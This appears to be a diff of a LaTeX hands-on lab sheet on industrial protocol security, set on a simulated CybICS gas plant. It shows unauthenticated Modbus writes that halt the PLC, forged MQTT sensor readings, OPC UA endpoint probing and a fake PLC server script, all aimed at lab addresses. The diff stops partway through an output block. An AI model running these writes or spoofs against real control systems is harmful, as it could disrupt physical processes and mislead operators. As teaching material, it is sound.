@@ -15,29 +15,34 @@
 \labheader
 
 \begin{goalbox}
-Touch three industrial protocols in the same lab session and watch the
-security delta with your own eyes. Read and write Modbus without
-authentication, browse an OPC UA server in anonymous mode, publish and
-wildcard-subscribe an MQTT topic, then fill in a side-by-side comparison
-table. Stretch goal: spin up a fake PLC in 20 lines of Python.
+Touch three industrial protocols of the same plant in one lab session and
+watch the security delta with your own eyes. Read and write the CybICS
+gas plant's PLC over Modbus without authentication, ask its OPC UA server
+what security it offers (and get refused), read and fake its telemetry
+on an MQTT broker, then fill in a side-by-side comparison table. Stretch
+goal: spin up a fake PLC in 20 lines of Python.
 \end{goalbox}
 
 \section*{0 -- Mental model before you start}
 
-Three IT analogues will carry you through the whole lab. Keep them in mind
-as you run each step:
+The lab plant is \textbf{CybICS}, an open-source training plant: a gas
+storage tank (GST) feeds a compressor, which fills a high-pressure tank
+(HPT); a system valve feeds the consumer. An OpenPLC controller
+(\texttt{172.18.0.3}) runs the logic, an HMI shows it to the operator.
+The same process values leave the plant on three protocols:
 
 \begin{itemize}[leftmargin=*, nosep]
   \item \textbf{Modbus} $\approx$ a tiny key--value store. Sixteen-bit
         addresses, no schema, no auth. Think Redis on a public IP with
-        no \texttt{requirepass}.
+        no \texttt{requirepass}. The PLC speaks it on port 502.
   \item \textbf{OPC UA} $\approx$ a typed REST resource tree. Browse
         nodes, read attributes, subscribe to changes. Think a JSON API
-        with optional mTLS -- where the lab server also accepts
-        clients that skip it.
+        with optional mTLS and a login. The plant's OPC UA server
+        (\texttt{172.18.0.5}) mirrors the PLC's values.
   \item \textbf{MQTT} $\approx$ a pub/sub broker. Think Kafka or Redis
-        pub/sub. The broker is the choke point: own it and you own
-        everything that flows through it.
+        pub/sub. An IIoT edge gateway (\texttt{172.18.0.31}) reads the
+        PLC and publishes its values on the broker
+        (\texttt{172.18.0.30}), as a cloud connector would.
 \end{itemize}
 
 You do not need to know any electrical engineering or ladder logic to
@@ -46,62 +51,71 @@ just a memory address with a different label on it.
 
 \section*{1 -- Pre-flight}
 
-\begin{stepbox}{1.1 -- Bring the stack up}
-From the repository root:
+\begin{stepbox}{1.1 -- Bring the lab up}
+On your computer, from the repository root:
 \begin{lstlisting}[language=bash]
 cd bachelor/labs/_stack
-docker compose up -d
-docker compose ps
+./lab up
+./lab check
 \end{lstlisting}
-\emph{Expected:} services \texttt{openplc}, \texttt{opcua}, \texttt{mqtt},
-and \texttt{student} report \texttt{running} (and \texttt{openplc-init}
-sits in \texttt{exited (0)} once it has uploaded the demo program).
+\emph{Expected:} \texttt{./lab up} lists the web pages of the lab;
+\texttt{./lab check} ends with \texttt{The lab is healthy and
+contained.}
 \end{stepbox}
 
-\begin{stepbox}{1.2 -- Verify each service answers}
+\begin{stepbox}{1.2 -- Open the attacker terminal}
+Open \texttt{http://127.0.0.1:7681} in your browser (or run
+\texttt{./lab shell} in \texttt{\_stack}). This is the attacker host,
+\texttt{172.18.0.100}. Everything from here on runs in that terminal
+unless the step says otherwise. It has \texttt{python3} with
+\texttt{pymodbus}, \texttt{asyncua} and \texttt{paho-mqtt},
+\texttt{mosquitto\_pub}/\texttt{mosquitto\_sub}, \texttt{tcpdump} and
+\texttt{tshark}. For the steps that need a second shell, open the page
+in a second tab.
+\end{stepbox}
+
+\begin{stepbox}{1.3 -- Verify each service answers}
 \par\noindent\begin{minipage}{\linewidth}
 \begin{lstlisting}[language=bash]
-docker compose exec student bash -c '
-  echo "--- Modbus (502/tcp)";   nc -zv 172.28.0.10 502  || true
-  echo "--- OPC UA (4840/tcp)";  nc -zv 172.28.0.11 4840 || true
-  echo "--- MQTT   (1883/tcp)";  nc -zv 172.28.0.12 1883 || true
-'
+nc -zv 172.18.0.3  502    # Modbus, the PLC
+nc -zv 172.18.0.5  4840   # OPC UA server
+nc -zv 172.18.0.30 1883   # MQTT broker
 \end{lstlisting}
 \end{minipage}\par
-\emph{Expected:} three lines saying \texttt{open} or \texttt{succeeded}.
-If any line says \texttt{refused}, re-check \texttt{docker compose ps}
-before continuing -- nothing in the lab works without all three.
-\end{stepbox}
-
-\begin{stepbox}{1.3 -- Open a working shell in the student container}
-\begin{lstlisting}[language=bash]
-docker compose exec student bash
-\end{lstlisting}
-Everything from here on runs \emph{inside} that container unless the step
-says otherwise. The container has \texttt{python3}, \texttt{pymodbus},
-\texttt{asyncua}, \texttt{paho-mqtt}, \texttt{mosquitto\_pub}/
-\texttt{mosquitto\_sub}, \texttt{tcpdump}, and \texttt{tshark} pre-installed.
+\emph{Expected:} three lines ending in \texttt{succeeded!}. If any line
+says \texttt{refused}, run \texttt{./lab check} again on your computer
+before continuing.
 \end{stepbox}
 
 \section*{2 -- Modbus: a key--value store with no password}
 
-\begin{stepbox}{2.1 -- Honest read of holding registers}
-Holding registers are 16-bit cells indexed 0..65535. Think of them as
-\texttt{GET key} on a Redis instance with integer keys.
+\begin{stepbox}{2.1 -- Honest read of the plant}
+Holding registers are 16-bit cells indexed 0..65535, coils are single
+bits. Think of them as \texttt{GET key} on a Redis instance with integer
+keys. The course script reads what the HMI reads:
 \begin{lstlisting}[language=bash]
-python3 /labs/scripts/modbus_read.py
+python3 /labs/scripts/modbus_read.py -n 3
 \end{lstlisting}
-\emph{Expected output} (freshly booted PLC):
+\emph{Expected output} (one line per reading on screen, wrapped here; your
+pressures differ, they move every second):
 \begin{lstlisting}
-Registers 0..9: [0, 0, 0, 0, 0, 0, 0, 0, 0, 0]
+GST 113 bar | HPT  80 bar | stop 0 | manual 0 | operational 1 | blowout 0
+   || compressor 1 | valve 1 | refill 1 | heartbeat 0
+GST 113 bar | HPT  81 bar | stop 0 | manual 0 | operational 1 | blowout 0
+   || compressor 1 | valve 1 | refill 1 | heartbeat 1
+GST 111 bar | HPT  82 bar | stop 0 | manual 0 | operational 1 | blowout 0
+   || compressor 1 | valve 1 | refill 1 | heartbeat 0
 \end{lstlisting}
-The demo program keeps its state in coils, not registers, so zeros
-are normal. Non-zero values mean an earlier lab wrote them (OpenPLC
-keeps written values until its runtime restarts).
+The script reads holding registers 1124--1134 (GST, HPT, \texttt{stop},
+\texttt{manual}, \emph{operational}, blowout) and coils 0--3
+(heartbeat, compressor, valve, refill). OpenPLC puts the program's
+memory word \texttt{\%MW}\emph{n} at register 1024\,+\,\emph{n}, so \texttt{gst}
+(\texttt{\%MW100}) is register 1124.
 \end{stepbox}
 
 \begin{stepbox}{2.2 -- Capture the request on the wire}
-Start a packet capture, do one read, then stop the capture:
+The attacker terminal sees its own traffic. Start a capture, do one
+read, then stop the capture:
 \begin{lstlisting}[language=bash]
 tcpdump -i eth0 -w /labs/captures/lab04-mb.pcap port 502 &
 TCPDUMP_PID=$!
@@ -112,16 +126,17 @@ kill -INT $TCPDUMP_PID
 wait $TCPDUMP_PID 2>/dev/null
 ls -lh /labs/captures/lab04-mb.pcap
 \end{lstlisting}
-\emph{Expected:} a non-empty pcap file of about 1\,KB (10 packets).
-Without the second \texttt{sleep 1}, tcpdump is killed before it
-hands the buffered packets over and the file stays empty (24-byte header).
+\emph{Expected:} \texttt{13 packets captured} and a file of about
+1.2\,KB: one TCP connection with two requests (registers, then coils).
+Without the second \texttt{sleep 1}, tcpdump is killed before it hands
+the buffered packets over and the file stays empty (24-byte header).
 \end{stepbox}
 
 \begin{stepbox}{2.3 -- Decode the MBAP header byte by byte}
 Modbus TCP wraps the original serial PDU in a 7-byte \emph{MBAP} header.
-Use \texttt{tshark} to print one full request:
+Use \texttt{tshark} to print the first request:
 \begin{lstlisting}[language=bash]
-tshark -r /labs/captures/lab04-mb.pcap -O mbtcp,modbus -Y modbus | head -20
+tshark -r /labs/captures/lab04-mb.pcap -O mbtcp,modbus -Y modbus | head -15
 \end{lstlisting}
 \par\noindent\begin{minipage}{\linewidth}
 \emph{Expected fields} in the request (\texttt{-O} expands only the
@@ -134,11 +149,15 @@ Modbus/TCP
     Unit Identifier: 1
 Modbus
     .000 0011 = Function Code: Read Holding Registers (3)
-    Reference Number: 0
-    Word Count: 10
+    Reference Number: 1124
+    Word Count: 11
 \end{lstlisting}
 \end{minipage}\par
-Now line that up with the seven MBAP bytes plus the PDU:
+Now line that up with the seven MBAP bytes plus the PDU. This prints
+them in hex (the last 12 bytes of the first frame):
+\begin{lstlisting}[language=bash]
+tshark -r /labs/captures/lab04-mb.pcap -Y modbus -x | head -5
+\end{lstlisting}
 \begin{center}\small
 \begin{tabular}{@{}lll@{}}
 \toprule
@@ -147,10 +166,10 @@ Now line that up with the seven MBAP bytes plus the PDU:
 \texttt{00 01} & Transaction ID  & request correlation cookie \\
 \texttt{00 00} & Protocol ID     & always 0 for Modbus \\
 \texttt{00 06} & Length          & bytes that follow \\
-\texttt{01}    & Unit ID         & gateway / slave selector \\
+\texttt{01}    & Unit ID         & gateway / device selector \\
 \texttt{03}    & Function code   & verb -- here ``read regs'' \\
-\texttt{00 00} & Reference no.   & start key \\
-\texttt{00 0A} & Word count      & number of keys to read \\
+\texttt{04 64} & Reference no.   & start key (1124) \\
+\texttt{00 0B} & Word count      & number of keys to read (11) \\
 \bottomrule
 \end{tabular}
 \end{center}
@@ -158,114 +177,163 @@ There is no token, no MAC, no session ID. Anyone who can send these
 twelve bytes is ``authenticated''.
 \end{stepbox}
 
+\begin{warnbox}
+The next step writes to a running PLC. It works because Modbus has
+\emph{no} authentication, not because of a bug. Never aim these scripts
+at a device you do not own. The same twelve bytes that stop this
+simulated compressor can trip a real breaker in a real substation.
+\end{warnbox}
+
 \begin{stepbox}{2.4 -- Write without authentication}
-Function code \texttt{0x05} is \emph{Write Single Coil}. A coil is a
-1-bit output on the PLC -- in the demo program, coil \texttt{0} drives
-output \texttt{QX0.0}.
+Function code \texttt{0x06} is \emph{Write Single Register}. Register
+1128 is the PLC's \texttt{stop} setpoint (0 = run). Open the HMI (\texttt{http://127.0.0.1:1881}) or the plant view
+(\texttt{http://127.0.0.1:8090}) next to the terminal, then:
 \begin{lstlisting}[language=bash]
-python3 /labs/scripts/modbus_inject.py
+python3 /labs/scripts/modbus_inject.py stop
+python3 /labs/scripts/modbus_read.py
 \end{lstlisting}
 \emph{Expected output:}
 \begin{lstlisting}
-Write result: WriteCoilResponse(0) => True
+FC 06 write HR 1128 := 1: accepted; read back 1
+GST 118 bar | HPT  83 bar | stop 1 | manual 0 | operational 0 | blowout 0
+   || compressor 0 | valve 0 | refill 0 | heartbeat 0
 \end{lstlisting}
-Open the OpenPLC web UI at \texttt{http://127.0.0.1:8080} (default login
-\texttt{openplc} / \texttt{openplc}) and check the \emph{Monitoring}
-page: \texttt{Motor} (\texttt{\%QX0.0}) is now \texttt{TRUE}, and
-\texttt{Lamp} follows one scan later. Both stay on -- the program's
-seal-in latch adopts your write. Nothing logged the change, nothing
-asked who you were.
-\end{stepbox}
-
-\begin{stepbox}{2.5 -- Confirm by reading back}
+Within one scan (50\,ms) the PLC switches every output off: compressor,
+valve and refill stop, the plant is no longer operational. The value
+stays: a setpoint persists until someone writes it back. Check the
+OpenPLC \emph{Monitoring} page (\texttt{http://127.0.0.1:8080}, login
+\texttt{openplc} / \texttt{openplc}): \texttt{stop} (\texttt{\%MW104})
+reads 1. Nothing asked who you were. Put the plant back:
 \begin{lstlisting}[language=bash]
-python3 -c '
-from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-print("Coil 0:", c.read_coils(address=0, count=1, slave=1).bits[0])
-c.close()
-'
+python3 /labs/scripts/modbus_inject.py run
 \end{lstlisting}
-\emph{Expected:} \texttt{Coil 0: True}. The bit you just flipped is now
-the ground truth of the ``physical'' output -- with zero credentials.
 \end{stepbox}
 
-\begin{warnbox}
-This works because Modbus has \emph{no} authentication, not because of a
-bug. Never aim these scripts at a device you do not own. The same six
-bytes that flipped a simulated coil can trip a real breaker in a real
-substation.
-\end{warnbox}
+\begin{stepbox}{2.5 -- Not every register obeys}
+Now try to fake a sensor: write 250\,bar into the HPT register (1126)
+and read it back three times, 0.1\,s apart:
+\begin{lstlisting}[language=Python]
+python3 - <<'EOF'
+import time
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
+c.write_register(1126, 250, device_id=1)          # HPT := 250 bar?
+for _ in range(3):
+    r = c.read_holding_registers(1126, count=1, device_id=1)
+    print("HPT", r.registers[0])
+    time.sleep(0.1)
+c.close()
+EOF
+\end{lstlisting}
+\emph{Expected output} (the real pressure differs):
+\begin{lstlisting}
+HPT 250
+HPT 66
+HPT 65
+\end{lstlisting}
+The write is accepted, but the value is gone within milliseconds: the
+process simulation (the PLC's field I/O) writes the measured pressure
+into that register about 50 times a second. Like a real input, it is
+\emph{forced} by the field. A setpoint (\texttt{stop}) persists; a
+measurement does not. Remember the difference for Lab~05.
+\end{stepbox}
 
-\section*{3 -- OPC UA: typed REST tree, but anonymous}
+\section*{3 -- OPC UA: a typed tree that asks for a login}
 
-\begin{stepbox}{3.1 -- Browse the namespace}
-OPC UA exposes a graph of \emph{nodes} the same way a REST API exposes a
-tree of resources. The script walks the \texttt{Objects} folder, one
-level deep:
+\begin{stepbox}{3.1 -- Ask the server what it offers}
+An OPC UA client first asks for the server's \emph{endpoints}: the
+combinations of security policy, message mode and login types it
+accepts. That needs no session:
 \begin{lstlisting}[language=bash]
 python3 /labs/scripts/opcua_browse.py
 \end{lstlisting}
-\emph{Expected output} (abridged; asyncua prints each browse name as
-a \texttt{QualifiedName}):
+\emph{Expected output} (two lines on screen, wrapped here):
 \begin{lstlisting}
-Connected to: opc.tcp://172.28.0.11:4840
- - QualifiedName(NamespaceIndex=1, Name='the answer')
- - QualifiedName(NamespaceIndex=1, Name='Demo')
- - QualifiedName(NamespaceIndex=0, Name='Server')
- - QualifiedName(NamespaceIndex=1, Name='current time')
- ...
+endpoint  policy=None            mode=None
+          logins: Anonymous, Certificate, UserName
+endpoint  policy=Basic256Sha256  mode=SignAndEncrypt
+          logins: Anonymous, Certificate, UserName
 \end{lstlisting}
-The node list and its order vary across open62541 builds, but
-\texttt{Server} in namespace~0 (part of the standard address space) and
-at least one node in namespace~1 must show up.
+Two endpoints: one with no signing and no encryption, one signed and
+encrypted. Both list \emph{Anonymous} as a login type.
 \end{stepbox}
 
-\begin{stepbox}{3.2 -- Capture the handshake}
+\needspace{20\baselineskip}
+\begin{stepbox}{3.2 -- Try an anonymous session}
+Take the server at its word and open a session without a login:
+\begin{lstlisting}[language=Python]
+python3 - <<'EOF'
+import asyncio
+from asyncua import Client
+
+async def main():
+    try:
+        async with Client("opc.tcp://172.18.0.5:4840") as c:   # no login
+            print(await c.nodes.objects.get_children())
+    except Exception as e:
+        print("refused:", type(e).__name__)
+
+asyncio.run(main())
+EOF
+\end{lstlisting}
+\emph{Expected output} (asyncua first logs a long
+\texttt{ServiceFault} line):
+\begin{lstlisting}
+refused: BadUserAccessDenied
+\end{lstlisting}
+The server advertises anonymous logins but refuses them: browsing the
+plant's values needs an account. Finding one is a CybICS challenge, so
+this sheet does not give it. Go further: CybICS challenge
+\emph{OPC-UA} on the landing page (\texttt{http://127.0.0.1:8082/ctf}).
+\end{stepbox}
+
+\begin{stepbox}{3.3 -- Capture the handshake}
 \begin{lstlisting}[language=bash]
 tcpdump -i eth0 -w /labs/captures/lab04-ua.pcap port 4840 &
 TCPDUMP_PID=$!
 sleep 1
 python3 /labs/scripts/opcua_browse.py
+# now run the anonymous-session snippet of 3.2 again
 sleep 1                   # let tcpdump flush its buffer
 kill -INT $TCPDUMP_PID
 wait $TCPDUMP_PID 2>/dev/null
 ls -lh /labs/captures/lab04-ua.pcap
 \end{lstlisting}
-\emph{Expected:} a pcap of roughly 15\,KB.
+\emph{Expected:} about 36 packets, a pcap of roughly 13\,KB.
 \end{stepbox}
 
-\begin{stepbox}{3.3 -- Read the security policy off the wire}
+\begin{stepbox}{3.4 -- Read the security policy off the wire}
 OPC UA has its own dissector in Wireshark / tshark, but you have to tell
 it the port:
 \begin{lstlisting}[language=bash]
-tshark -r /labs/captures/lab04-ua.pcap \
-       -d tcp.port==4840,opcua -Y opcua -O opcua | less
+tshark -r /labs/captures/lab04-ua.pcap -d tcp.port==4840,opcua \
+       -Y opcua -O opcua | less
 \end{lstlisting}
-In the \texttt{OpenSecureChannelRequest} the critical fields are the
-policy and the mode; the identity token travels later, in the
-\texttt{ActivateSessionRequest}:
+Search (\texttt{/}) for these fields. The first two are in the
+\texttt{OpenSecureChannel} request, the token in the
+\texttt{ActivateSessionRequest}, the result in the
+\texttt{ServiceFault} that answers it:
 \begin{lstlisting}
 SecurityPolicyUri: http://opcfoundation.org/UA/SecurityPolicy#None
 MessageSecurityMode: None (0x00000001)
 ...
 AnonymousIdentityToken: AnonymousIdentityToken
-    PolicyId: open62541-anonymous-policy
+    PolicyId: anonymous
+...
+ServiceResult: 0x801f0000 [BadUserAccessDenied]
 \end{lstlisting}
-\emph{Translation:} no signing, no encryption, no client cert, no user
-name. The handshake exists, but it negotiates the empty cipher suite.
-Every message after the OPN -- including the browse results you just
-printed -- is plaintext. The endpoint list in the
-\texttt{CreateSessionResponse} shows that the server \emph{also} offers
-signed and encrypted endpoints; the client simply asked for None and
-the server accepted.
+\emph{Translation:} no signing, no encryption, no client certificate.
+The handshake exists, but the client asked for the empty cipher suite
+and the server accepted. Every message after the \texttt{OPN} -- the
+endpoint list, the session request, the refusal -- is plaintext, and so
+would be every value a logged-in client reads on this endpoint. The
+login protects \emph{who} may read; it does not protect the wire.
 \end{stepbox}
 
-\begin{stepbox}{3.4 -- Why the default is ``None''}
-Why does the open62541 example still offer
-\texttt{SecurityPolicy=None} next to its secured endpoints, and why do
-clients pick it? Three honest reasons that students should
-internalise:
+\begin{stepbox}{3.5 -- Why ``None'' is still offered}
+Why does a server offer \texttt{SecurityPolicy=None} next to its
+secured endpoint, and why do clients pick it? Three honest reasons
+that students should internalise:
 \begin{itemize}[leftmargin=*, nosep]
   \item \textbf{Bootstrapping.} Mutual X.509 needs a CA, a server cert,
         and a client cert. None of that exists out of the box.
@@ -277,41 +345,63 @@ internalise:
 \end{itemize}
 {\raggedright The protocol \emph{can} be secured (\texttt{Basic256Sha256},
 \texttt{Aes256\_Sha256\_RsaPss}, signed-and-encrypted, certificate-based
-user tokens). The lab server shows you what most field deployments
-actually look like.\par}
+user tokens, no anonymous token). The lab server shows the half-way
+state many field deployments are in: a login, but a plaintext
+endpoint still open.\par}
 \end{stepbox}
 
 \section*{4 -- MQTT: Kafka without auth}
 
-The lab broker (\texttt{eclipse-mosquitto}) is configured with
-\texttt{allow\_anonymous true} and no ACLs. That is a faithful copy of
-the majority of internet-facing MQTT brokers on Shodan today.
+The lab broker (\texttt{eclipse-mosquitto}) accepts anonymous clients and
+has no ACLs, as many IIoT brokers are shipped. The edge gateway
+publishes the plant's values on it once a second, under
+\texttt{cybics/\ldots}.
 
-\begin{stepbox}{4.1 -- Subscribe to a topic, then publish into it}
-Open a \emph{second} student shell (run \texttt{docker compose exec
-student bash} again in another terminal). In one shell, subscribe:
+\begin{stepbox}{4.1 -- Wildcard subscription = full telemetry firehose}
+MQTT topics are slash-separated paths; \texttt{\#} matches everything
+below a point in the tree, \texttt{+} matches a single level. In a
+second shell:
 \begin{lstlisting}[language=bash]
-mosquitto_sub -h 172.28.0.12 -t 'sensors/vibration' -v
+mosquitto_sub -h 172.18.0.30 -t 'cybics/#' -v
 \end{lstlisting}
-In the other shell, publish:
-\begin{lstlisting}[language=bash]
-mosquitto_pub -h 172.28.0.12 -t 'sensors/vibration' \
-              -m '{"v": 3.7, "ts": 1700000000}'
-\end{lstlisting}
-\emph{Expected} in the subscriber shell:
+\par\noindent\begin{minipage}{\linewidth}
+\emph{Expected} (the values move; a new set arrives every second):
 \begin{lstlisting}
-sensors/vibration {"v": 3.7, "ts": 1700000000}
+cybics/gateway/status online
+cybics/gst/pressure 96
+cybics/hpt/pressure 70
+cybics/plc/stop 0
+cybics/plc/manual 0
+cybics/system/operational 1
+cybics/blowout/open 0
+cybics/compressor/on 1
+cybics/valve/open 1
 \end{lstlisting}
-You never authenticated. The broker did not care.
+\end{minipage}\par
+You never authenticated; the broker did not care. On a real broker
+without ACLs that single \texttt{\#} subscription is the plant's whole
+telemetry feed, in real time, in plaintext. Leave it running.
 \end{stepbox}
 
-\begin{stepbox}{4.2 -- Publish a burst with the helper script}
+\begin{stepbox}{4.2 -- Inject a forged sensor reading}
+Nothing stops an unauthenticated client from \emph{publishing} either.
+In the first shell:
 \begin{lstlisting}[language=bash]
-python3 /labs/scripts/mqtt_publish.py
+python3 /labs/scripts/mqtt_publish.py cybics/hpt/pressure 42 -n 3
 \end{lstlisting}
-\emph{Expected:} five JSON messages arrive in the subscriber shell, one
-every 200\,ms, the script prints \texttt{published 5 messages...} and
-exits.
+\emph{Expected} in the subscriber (abridged to that topic):
+\begin{lstlisting}
+cybics/hpt/pressure 71
+cybics/hpt/pressure 42
+cybics/hpt/pressure 72
+cybics/hpt/pressure 42
+\end{lstlisting}
+Your \texttt{42} sits between the gateway's real values, and nothing in
+the message tells a subscriber which is which. If a dashboard trusts
+the broker, it just showed a pressure drop that never happened. Now
+check the PLC: \texttt{python3 /labs/scripts/modbus\_read.py} still
+shows the real HPT. The fake went to everyone who \emph{listens}, not
+to the controller.
 \end{stepbox}
 
 \begin{stepbox}{4.3 -- Capture and decode an MQTT exchange}
@@ -319,54 +409,31 @@ exits.
 tcpdump -i eth0 -w /labs/captures/lab04-mq.pcap port 1883 &
 TCPDUMP_PID=$!
 sleep 1
-python3 /labs/scripts/mqtt_publish.py
+python3 /labs/scripts/mqtt_publish.py cybics/hpt/pressure 42
 sleep 1                   # let tcpdump flush its buffer
 kill -INT $TCPDUMP_PID
 wait $TCPDUMP_PID 2>/dev/null
-tshark -r /labs/captures/lab04-mq.pcap -Y mqtt -O mqtt | head -40
+tshark -r /labs/captures/lab04-mq.pcap -Y mqtt -O mqtt | less
 \end{lstlisting}
-\emph{Expected:} you should see a \texttt{Connect Command}
-(\texttt{User Name Flag: Not set}), one \texttt{Connect Ack} with
-\texttt{Return Code: Connection Accepted (0)},
-then \texttt{PUBLISH} frames with the topic and JSON payload entirely in
-the clear. Body and headers are visible to anyone on the segment.
+{\raggedright \emph{Expected:} a \texttt{Connect Command}
+(\texttt{User Name Flag: Not set}, \texttt{Password Flag: Not set}),
+a \texttt{Connect Ack} with \texttt{Return Code: Connection Accepted
+(0)}, one \texttt{Publish Message} with
+\texttt{Topic: cybics/hpt/pressure} and \texttt{Message: 3432} (the
+bytes of the text \texttt{42}), then a \texttt{Disconnect Req}. Topic
+and payload are visible to anyone on the segment.\par}
 \end{stepbox}
 
-\begin{stepbox}{4.4 -- Wildcard subscription = full telemetry firehose}
-MQTT topics are slash-separated paths; \texttt{\#} matches everything
-below a point in the tree, \texttt{+} matches a single level.
-
-\emph{Subscribe to the entire tree} (one shell):
+\begin{stepbox}{4.4 -- The broker tells you what it is}
+Mosquitto publishes its own status under \texttt{\$SYS}:
 \begin{lstlisting}[language=bash]
-mosquitto_sub -h 172.28.0.12 -t '#' -v
+mosquitto_sub -h 172.18.0.30 -t '$SYS/broker/version' -C 1 -v
 \end{lstlisting}
-\emph{Publish a few topics from the second shell}:
-\begin{lstlisting}[language=bash]
-mosquitto_pub -h 172.28.0.12 -t 'plant/lineA/pump1/rpm'  -m '1480'
-mosquitto_pub -h 172.28.0.12 -t 'plant/lineA/pump1/temp' -m '64'
-mosquitto_pub -h 172.28.0.12 -t 'plant/lineB/valve3/pos' -m 'OPEN'
-\end{lstlisting}
-\par\noindent\begin{minipage}{\linewidth}
-\emph{Expected in the wildcard subscriber:}
-\begin{lstlisting}
-plant/lineA/pump1/rpm 1480
-plant/lineA/pump1/temp 64
-plant/lineB/valve3/pos OPEN
-\end{lstlisting}
-\end{minipage}\par
-On a real broker without ACLs that single \texttt{\#} subscription is
-the entire plant's telemetry feed, in real time, in plaintext.
-\end{stepbox}
-
-\begin{stepbox}{4.5 -- Inject a forged sensor reading}
-Nothing stops an unauthenticated client from \emph{publishing} either:
-\begin{lstlisting}[language=bash]
-mosquitto_pub -h 172.28.0.12 -t 'plant/lineA/pump1/rpm' -m '99999'
-\end{lstlisting}
-The wildcard subscriber sees \texttt{plant/lineA/pump1/rpm 99999}
-indistinguishable from a real measurement. If a downstream dashboard
-trusts the broker, it just rendered a false alarm. If a control loop
-trusts the broker, it just acted on a lie.
+\emph{Expected:} \texttt{\$SYS/broker/version mosquitto version
+2.1.4}. A free version banner, the MQTT twin of an HTTP
+\texttt{Server:} header. (The \texttt{\#} subscription of 4.1 does not
+show it: \texttt{\#} does not match topics that start with
+\texttt{\$}.) Stop the subscriber with Ctrl-C.
 \end{stepbox}
 
 \needspace{24\baselineskip}
@@ -380,27 +447,27 @@ as evidence, not opinion.
 \begin{center}\footnotesize
 \begin{tabular}{@{}>{\raggedright\arraybackslash}p{2.4cm}>{\raggedright\arraybackslash}p{3.3cm}>{\raggedright\arraybackslash}p{3.3cm}>{\raggedright\arraybackslash}p{3.3cm}@{}}
 \toprule
-\textbf{Dimension} & \textbf{Modbus TCP} & \textbf{OPC UA (default)} & \textbf{MQTT (plaintext)} \\
+\textbf{Dimension} & \textbf{Modbus TCP} & \textbf{OPC UA (lab server)} & \textbf{MQTT (plaintext)} \\
 \midrule
 Authentication
   & None -- 7-byte MBAP, no token
-  & Anonymous endpoint, \texttt{SecurityPolicy=\allowbreak None}
-  & \texttt{allow\_anonymous true}, no ACL \\
+  & Login required; anonymous offered but refused
+  & Anonymous clients accepted, no ACL \\
 Integrity
   & No MAC, no checksum beyond TCP
-  & Sign mode disabled (None policy)
+  & None endpoint: no signing; Basic256Sha256 endpoint: signed
   & TCP only -- no app-layer MAC \\
 Confidentiality
   & Cleartext on 502/tcp
-  & Cleartext after OPN
+  & Cleartext after OPN on the None endpoint
   & Cleartext on 1883/tcp \\
 Ease of misuse
   & 12 bytes to read or write
-  & Browse + write in 10 lines of Python
+  & Needs an account first, then 10 lines of Python
   & One \texttt{mosquitto\_pub} command \\
 Where you'd accept it
   & Air-gapped cell, behind a data-diode or firewall
-  & Configured with \texttt{Basic256Sha256}, mutual X.509, no anonymous endpoint
+  & \texttt{Basic256Sha256} SignAndEncrypt only, mutual X.509, no None endpoint
   & TLS on 8883 + per-client ACLs + per-topic permissions \\
 \bottomrule
 \end{tabular}
@@ -419,7 +486,7 @@ have the model:
 \midrule
 Holding register   & Redis integer key      & \texttt{requirepass} not set \\
 Coil               & Boolean flag in KV     & Anyone can flip it \\
-OPC UA node        & REST resource          & API with no TLS, no auth \\
+OPC UA node        & REST resource          & Login, but no TLS on one endpoint \\
 SecurityPolicy=None & TLS-disabled HTTPS    & Hostname says https, wire does not \\
 MQTT topic         & Kafka topic            & No ACL on producer or consumer \\
 MQTT \texttt{\#}   & \texttt{SELECT *}      & One subscription = full firehose \\
@@ -441,23 +508,28 @@ function code''.
 \end{stepbox}
 
 \begin{stepbox}{6.2 -- Write the fake server}
-The fake runs in the student container. Every container has its own
-network stack, so port 502 is free there and the real PLC can keep
-running. Save as \texttt{/tmp/fake\_plc.py} inside the student container
-(\texttt{vim} or \texttt{cat > /tmp/fake\_plc.py <{}<{}'EOF'}\dots\texttt{EOF}):
+The fake runs in the attacker terminal. Every container has its own
+network stack, so port 502 is free there and the real PLC keeps
+running. Save as \texttt{/tmp/fake\_plc.py} (\texttt{vim} or
+\texttt{nano}, or \texttt{cat > /tmp/fake\_plc.py <{}<{}'EOF'}
+\dots\texttt{EOF}):
 \par\noindent\begin{minipage}{\linewidth}\vspace*{\medskipamount}
 \begin{lstlisting}[language=Python]
 from pymodbus.server import StartTcpServer
 from pymodbus.datastore import (
-    ModbusSequentialDataBlock, ModbusSlaveContext, ModbusServerContext,
+    ModbusSequentialDataBlock, ModbusDeviceContext, ModbusServerContext,
 )
 
-# Fake "process": registers 0..9 lie about a sensor that reads 4242.
-block = ModbusSequentialDataBlock(0, [4242] * 100)
-slave = ModbusSlaveContext(hr=block, ir=block, co=block, di=block)
-ctx   = ModbusServerContext(slaves=slave, single=True)
+# A fake CybICS PLC that reports a calm plant, whatever really happens.
+regs = [0] * 1136
+regs[1124], regs[1126], regs[1132] = 80, 80, 1   # GST, HPT, operational
+coils = [False, True, True, False]               # compressor, valve on
+# pymodbus adds 1 to every request address, so the blocks start at 1
+plc = ModbusDeviceContext(hr=ModbusSequentialDataBlock(1, regs),
+                          co=ModbusSequentialDataBlock(1, coils))
+ctx = ModbusServerContext(devices=plc, single=True)
 
-print("Fake PLC listening on 0.0.0.0:502 -- registers report 4242")
+print("Fake PLC on 0.0.0.0:502 -- GST 80, HPT 80, all fine")
 StartTcpServer(context=ctx, address=("0.0.0.0", 502))
 \end{lstlisting}
 \end{minipage}\par
@@ -467,38 +539,42 @@ python3 /tmp/fake_plc.py
 \end{lstlisting}
 \end{stepbox}
 
+\needspace{16\baselineskip}
 \begin{stepbox}{6.3 -- Confirm the spoof from a second shell}
-In a second student shell, point a copy of the read script at the fake
-(\texttt{127.0.0.1} is the student container itself):
+In the second shell, point the read script at the fake
+(\texttt{127.0.0.1} is the attacker terminal itself):
 \begin{lstlisting}[language=bash]
-sed 's/172.28.0.10/127.0.0.1/' /labs/scripts/modbus_read.py \
-    > /tmp/read_fake.py
-python3 /tmp/read_fake.py
+python3 /labs/scripts/modbus_read.py --host 127.0.0.1 -n 2
 \end{lstlisting}
-\emph{Expected output} (one line on screen):
+\emph{Expected output:}
 \begin{lstlisting}
-Registers 0..9: [4242, 4242, 4242, 4242, 4242,
-                 4242, 4242, 4242, 4242, 4242]
+GST  80 bar | HPT  80 bar | stop 0 | manual 0 | operational 1 | blowout 0
